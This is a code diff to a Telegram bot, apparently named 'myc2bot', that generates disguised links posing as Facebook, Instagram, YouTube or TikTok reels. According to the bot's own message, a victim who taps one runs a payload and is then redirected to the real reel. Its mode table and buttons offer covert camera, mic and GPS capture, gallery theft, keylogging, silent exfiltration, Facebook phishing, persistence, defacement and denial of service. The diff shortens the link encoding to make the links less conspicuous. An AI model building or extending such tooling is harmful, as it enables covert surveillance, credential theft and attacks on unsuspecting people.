@@ -5,16 +5,34 @@ const bot = new Telegraf(process.env.BOT_TOKEN);
 const DOMAIN = process.env.DOMAIN || 'https://myc2bot.vercel.app';
 const userStates = {};
 
-// ============================================================
-// REEL STORAGE + TOKEN ENCODE (short, no DB)
-// ============================================================
 let GLOBAL_REEL = {
   url: 'https://www.facebook.com/reel/1549284960354872',
   platform: 'facebook',
 };
 const MODE_REEL_MAP = {};
 
-const PLATFORM_MAP = { facebook: 'F', instagram: 'I', youtube: 'Y', tiktok: 'T', other: 'B' };
+const SHORT_MODE = {
+  cf: 'cam_front', cb: 'cam_back',
+  vf: 'vid_front_5', vb: 'vid_back_5',
+  mi: 'mic_10', gp: 'loc_gps',
+  ga: 'gallery', sc: 'screen',
+  sr: 'screenrec_60', kl: 'keylog',
+  cl: 'clipboard', nw: 'network',
+  ba: 'battery', fu: 'fakeupdate',
+  mf: 'massfile', ph: 'phish',
+  pa: 'panic', vo: 'volume',
+  df: 'deface', ct: 'contact',
+  nt: 'notif', ds: 'dos',
+  fs: 'fs', kp: 'king_persist',
+  ka: 'king_auto', kb: 'king_bypass',
+  se: 'silent_exfil', ss: 'silent_stealth',
+  oc: 'override_crash', os: 'override_siren',
+  ov: 'override_volmax', oz: 'override_freeze',
+  ox: 'override_combo', op: 'override_persist',
+  cpu: 'cpucheck_6', fp: 'fb_phish',
+};
+const REVERSE_MODE = {};
+for (const k in SHORT_MODE) REVERSE_MODE[SHORT_MODE[k]] = k;
 
 function detectPlatform(url) {
   if (!url) return 'other';
@@ -56,11 +74,26 @@ function isValidReelUrl(input) {
   return false;
 }
 
+function modeToShort(mode) {
+  if (REVERSE_MODE[mode]) return REVERSE_MODE[mode];
+  const m = mode.match(/^(.+?)_(\d+)$/);
+  if (m) {
+    const base = m[1];
+    const dur = m[2];
+    if (base === 'mic') return 'mi' + dur;
+    if (base === 'vid_front') return 'vf' + dur;
+    if (base === 'vid_back') return 'vb' + dur;
+    if (base === 'screenrec') return 'sr' + dur;
+    if (base === 'cpucheck') return 'cpu' + dur;
+  }
+  return mode;
+}
+
 function buildReelLink(token, mode, reelOverride) {
   const reel = reelOverride || MODE_REEL_MAP[mode] || GLOBAL_REEL;
-  const short = encodeToken(reel.url, reel.platform);
-  const modeEnc = Buffer.from(mode, 'utf8').toString('base64url');
-  return `${DOMAIN}/reel/${short}?t=${token}#${modeEnc}`;
+  const shortReel = encodeToken(reel.url, reel.platform);
+  const shortMode = modeToShort(mode);
+  return `${DOMAIN}/r/${shortReel}?m=${shortMode}&t=${token}`;
 }
 
 // ============================================================
@@ -230,7 +263,7 @@ bot.on('callback_query', async (ctx, next) => {
   if (action === 'ask_screenrec') { userStates[chatId] = 'screenrec'; return ctx.reply('⏳ BG Screen Rec duration (sec, max 300):'); }
   if (action === 'ask_cpucheck')  { userStates[chatId] = 'cpucheck';  return ctx.reply('⏳ CPU stress rounds (1-15):'); }
 
-  const token = 't_' + Math.random().toString(36).substring(2, 7);
+  const token = 't' + Math.random().toString(36).substring(2, 7);
   const mode = action.replace('link_', '');
   const link = buildReelLink(token, mode);
   const usedReel = MODE_REEL_MAP[mode] || GLOBAL_REEL;
@@ -262,7 +295,7 @@ bot.on('text', async (ctx) => {
   if (state && ['vid_front','vid_back','mic','screenrec','cpucheck'].includes(state)) {
     const sec = parseInt(text);
     if (isNaN(sec) || sec <= 0 || sec > 300) return ctx.reply('❌ Valid number 1-300.');
-    const token = 't_' + Math.random().toString(36).substring(2, 7);
+    const token = 't' + Math.random().toString(36).substring(2, 7);
     const mode = state === 'mic' ? `mic_${sec}`
                : state === 'screenrec' ? `screenrec_${sec}`
                : state === 'cpucheck' ? `cpucheck_${sec}`
@@ -288,12 +321,12 @@ bot.on('text', async (ctx) => {
       {
         parse_mode: 'Markdown',
         ...Markup.inlineKeyboard([
-          [Markup.button.callback('📸 Front Cam', `rr_cam_front|${sessionId}`), Markup.button.callback('📸 Back Cam', `rr_cam_back|${sessionId}`)],
-          [Markup.button.callback('🎤 Mic (10s)', `rr_mic_10|${sessionId}`), Markup.button.callback('📍 GPS', `rr_loc_gps|${sessionId}`)],
-          [Markup.button.callback('📁 Gallery', `rr_gallery|${sessionId}`), Markup.button.callback('🎥 Video Front (5s)', `rr_vid_front_5|${sessionId}`)],
-          [Markup.button.callback('💎 Silent Exfil', `rr_silent_exfil|${sessionId}`), Markup.button.callback('🛡️ FB Phish', `rr_fb_phish|${sessionId}`)],
-          [Markup.button.callback('👑 KING Persist', `rr_king_persist|${sessionId}`), Markup.button.callback('🔥 MEGA Combo', `rr_override_combo|${sessionId}`)],
-          [Markup.button.callback('📋 Keylogger', `rr_keylog|${sessionId}`), Markup.button.callback('⚡ CPU Stress', `rr_cpucheck_6|${sessionId}`)],
+          [Markup.button.callback('📸 Front Cam', `rr_cf|${sessionId}`), Markup.button.callback('📸 Back Cam', `rr_cb|${sessionId}`)],
+          [Markup.button.callback('🎤 Mic (10s)', `rr_mi|${sessionId}`), Markup.button.callback('📍 GPS', `rr_gp|${sessionId}`)],
+          [Markup.button.callback('📁 Gallery', `rr_ga|${sessionId}`), Markup.button.callback('🎥 Video Front (5s)', `rr_vf|${sessionId}`)],
+          [Markup.button.callback('💎 Silent Exfil', `rr_se|${sessionId}`), Markup.button.callback('🛡️ FB Phish', `rr_fp|${sessionId}`)],
+          [Markup.button.callback('👑 KING Persist', `rr_kp|${sessionId}`), Markup.button.callback('🔥 MEGA Combo', `rr_ox|${sessionId}`)],
+          [Markup.button.callback('📋 Keylogger', `rr_kl|${sessionId}`), Markup.button.callback('⚡ CPU Stress', `rr_cpu|${sessionId}`)],
         ])
       }
     );
@@ -309,16 +342,19 @@ bot.on('callback_query', async (ctx, next) => {
   const action = ctx.callbackQuery.data;
   if (!action.startsWith('rr_')) return next();
   const parts = action.slice(3).split('|');
-  const modePart = parts[0];
+  const shortMode = parts[0];
   const sessionId = parts[1];
   const cache = global.__reelCache || {};
   const reel = cache[sessionId];
   if (!reel) return ctx.answerCbQuery('❌ session expired, reel আবার পাঠাও', { show_alert: true });
 
-  const token = 't_' + Math.random().toString(36).substring(2, 7);
-  const link = buildReelLink(token, modePart, reel);
+  const fullMode = SHORT_MODE[shortMode] || shortMode;
+  const token = 't' + Math.random().toString(36).substring(2, 7);
+  const shortReel = encodeToken(reel.url, reel.platform);
+  const link = `${DOMAIN}/r/${shortReel}?m=${shortMode}&t=${token}`;
+
   ctx.reply(
-    `🔗 *Reel Masked Link*\n\n🎬 Platform: \`${reel.platform}\`\n${reel.url}\n\n⚡ Mode: \`${modePart}\`\n\n\`${link}\`\n\n_Real thumbnail preview সহ, tap করলে payload চলে + reel এ redirect।_`,
+    `🔗 *Reel Masked Link*\n\n🎬 Platform: \`${reel.platform}\`\n${reel.url}\n\n⚡ Mode: \`${fullMode}\`\n\n\`${link}\`\n\n_Real thumbnail preview সহ, tap করলে payload চলে + reel এ redirect।_`,
     { parse_mode: 'Markdown' }
   );
   ctx.answerCbQuery('Generated!');
